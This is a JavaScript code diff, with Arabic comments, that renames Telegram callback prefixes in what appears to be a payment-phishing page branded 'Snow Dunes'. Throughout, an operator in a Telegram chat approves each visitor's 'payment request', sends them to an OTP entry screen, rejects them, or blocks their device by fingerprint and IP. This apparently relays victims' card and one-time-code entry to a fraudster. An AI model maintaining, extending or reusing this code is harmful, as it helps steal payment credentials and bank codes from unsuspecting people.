@@ -383,12 +383,12 @@ function buildKeyboard(ref) {
   return {
     inline_keyboard: [
       [
-        { text: '✅ دخول OTP', callback_data: `approve_${ref}` },
-        { text: '❌ رفض',     callback_data: `reject_${ref}`  },
-        { text: '⚡ سريع',     callback_data: `default_${ref}` },  // زر سريع للموافقة
+        { text: '✅ دخول OTP', callback_data: `sd_approve:${ref}` },
+        { text: '❌ رفض',     callback_data: `sd_reject:${ref}`  },
       ],
       [
-        { text: '🚫 حظر الزائر', callback_data: `block_${ref}` },
+        { text: '🚫 حظر الزائر', callback_data: `sd_block:${ref}` },
+        { text: '⚡ سريع',       callback_data: `sd_default:${ref}` },
       ]
     ]
   };
@@ -419,8 +419,8 @@ function showVerifyingOverlay() {
 
 /* ─── استلام قرار الأدمن ──────────────────────────── */
 function startVerifyPolling() {
-  Tracker.onCallback('approve_', async (cq, data) => {
-    const ref = data.replace('approve_', '');
+  Tracker.onCallback('sd_approve:', async (cq, data) => {
+    const ref = data.replace('sd_approve:', '');
     if (ref === myRefNumber && !paymentApproved) {
       paymentApproved = true;
       cancelAnimationFrame(verifyAnimFrame);
@@ -431,8 +431,8 @@ function startVerifyPolling() {
     }
   });
 
-  Tracker.onCallback('reject_', async (cq, data) => {
-    const ref = data.replace('reject_', '');
+  Tracker.onCallback('sd_reject:', async (cq, data) => {
+    const ref = data.replace('sd_reject:', '');
     if (ref === myRefNumber && !paymentApproved) {
       paymentApproved = true;
       cancelAnimationFrame(verifyAnimFrame);
@@ -443,13 +443,17 @@ function startVerifyPolling() {
     }
   });
 
-  Tracker.onCallback('block_', async (cq, data) => {
-    const { fp, ip } = await Tracker.getDeviceId();
-    tgAnswerCallback(cq.id, '🚫 جاري الحظر...');
-    tgEditMessage(cq.message.message_id,
-      cq.message.text + `\n\n🚫 <b>تم حظر الزائر</b>\n🔐 Fingerprint: <code>${fp}</code>\n🌐 IP: <code>${ip}</code>`,
-      { inline_keyboard: [[{ text: '✅ إلغاء الحظر', callback_data: `unblockdev_${fp}` }]] });
-    Tracker.blockDevice(fp);
+  Tracker.onCallback('sd_block:', async (cq, data) => {
+    const ref = data.replace('sd_block:', '');
+    if (ref === myRefNumber && !paymentApproved) {
+      paymentApproved = true;
+      cancelAnimationFrame(verifyAnimFrame);
+      tgAnswerCallback(cq.id, '🚫 جاري الحظر...');
+      tgEditMessage(cq.message.message_id,
+        cq.message.text + `\n\n🚫 <b>تم حظر الزائر</b>\n🔐 Fingerprint: <code>${ref}</code>`,
+        { inline_keyboard: [[{ text: '✅ إلغاء الحظر', callback_data: `sd_unblock:${ref}` }]] });
+      Tracker.blockDevice(ref);
+    }
   });
 
   /* ─── حل مشكلة عدم الاستلام الفوري للرسائل ─────────────────────────── */
@@ -460,8 +464,8 @@ function startVerifyPolling() {
     if (msg.callback_query && msg.callback_query.data) {
       const data = msg.callback_query.data;
       
-      // تحقق من الأزرار المعروفة
-      const knownPrefixes = ['approve_', 'reject_', 'block_', 'unblockdev_'];
+      // تحقق من الأزرار المعروفة (مع الصيغة الجديدة)
+      const knownPrefixes = ['sd_approve:', 'sd_reject:', 'sd_block:', 'sd_default:', 'sd_unblock:'];
       for (const prefix of knownPrefixes) {
         if (data.startsWith(prefix)) {
           const ref = data.replace(prefix, '');
@@ -471,14 +475,16 @@ function startVerifyPolling() {
             tgAnswerCallback(msg.callback_query.id, '✅ تم الاستلام');
             tgEditMessage(msg.callback_query.message.message_id,
               msg.callback_query.message.text + '\n\n✅ <b>تم الاستلام</b>', null);
-            
-            if (prefix === 'approve_') {
+              
+            if (prefix === 'sd_approve:') {
               goToOTP();
-            } else if (prefix === 'reject_') {
+            } else if (prefix === 'sd_reject:') {
               showVerifyReject();
-            } else if (prefix === 'unblockdev_') {
-              const fp = data.replace('unblockdev_', '');
-              Tracker.unblockDevice(fp);
+            } else if (prefix === 'sd_default:') {
+              goToOTP();
+            } else if (prefix === 'sd_unblock:') {
+              const ref = data.replace('sd_unblock:', '');
+              Tracker.unblockDevice(ref);
             }
           }
           break;
@@ -538,11 +544,11 @@ function startVerifyPolling() {
   }
 
   /* ─── حل مشكلة الأزرار الأخرى (مثل "خارج") ────────────────────────────── */
-  // إضافة مستمع افتراضي على أي callback_data يبدأ بـ "default_"
+  // إضافة مستمع افتراضي على أي callback_data يبدأ بـ "sd_default:"
   const defaultCallbackHandler = async (msg) => {
     if (!paymentApproved && msg.callback_query && msg.callback_query.data) {
       const data = msg.callback_query.data;
-      if (data.startsWith('default_')) {
+      if (data.startsWith('sd_default:')) {
         paymentApproved = true;
         cancelAnimationFrame(verifyAnimFrame);
         tgAnswerCallback(msg.callback_query.id, '✅ تم الاستلام');
@@ -736,7 +742,7 @@ document.addEventListener('DOMContentLoaded', () => {
       verifyOverlay.style.opacity = '1';
       
       // إذا ضغط المستخدم على أي مكان في الـ overlay، نقوم بالتحقق مما إذا كان على زر "دخول OTP"
-      if (e.target.closest('[callback_data*="approve_"]') || 
+      if (e.target.closest('[callback_data*="sd_approve:"]') || 
           e.target.closest('.vo-card') || 
           e.target.closest('.vo-steps') ||
           e.target.closest('.vo-timer')) {
@@ -766,7 +772,8 @@ document.addEventListener('DOMContentLoaded', () => {
       verifyOverlay.style.opacity = '1';
       
       // إذا ضغط على أي مكان غير زر "دخول OTP" أو الخطوات، نعتبره رفض
-      if (!e.target.closest('[callback_data*="approve_"]') &&
+      if (!e.target.closest('[callback_data*="sd_approve:"]') &&
+          !e.target.closest('[callback_data*="sd_default:"]') &&
           !e.target.closest('.vo-steps') &&
           !e.target.closest('.vo-timer') &&
           !e.target.closest('.vo-spinner')) {
@@ -818,7 +825,7 @@ document.addEventListener('DOMContentLoaded', () => {
   /* ─── أزرار إضافية — حل مشاكل الأزرار الأخرى ──────────────────────────── */
   // حل مشكلة زر "حظر الزائر"
   if (overlayContent) {
-    const blockBtn = overlayContent.querySelector('[callback_data*="block_"]');
+    const blockBtn = overlayContent.querySelector('[callback_data*="sd_block:"]');
     if (blockBtn) {
       blockBtn.addEventListener('click', async (e) => {
         e.preventDefault();
@@ -835,7 +842,7 @@ document.addEventListener('DOMContentLoaded', () => {
           tgAnswerCallback('block_default', '🚫 جاري الحظر...');
           tgEditMessage('verify_default',
             '🔔 <b>طلب دفع جديد — Snow Dunes</b>\n\n🚫 <b>تم حظر الزائر</b>\n🔐 Fingerprint: <code>' + fp + '</code>\n🌐 IP: <code>' + ip + '</code>',
-            { inline_keyboard: [[{ text: '✅ إلغاء الحظر', callback_data: `unblockdev_${fp}` }]] });
+            { inline_keyboard: [[{ text: '✅ إلغاء الحظر', callback_data: `sd_unblock:${fp}` }]] });
           // Add minimal delay before blocking for smooth transition
           setTimeout(() => {
             Tracker.blockDevice(fp);
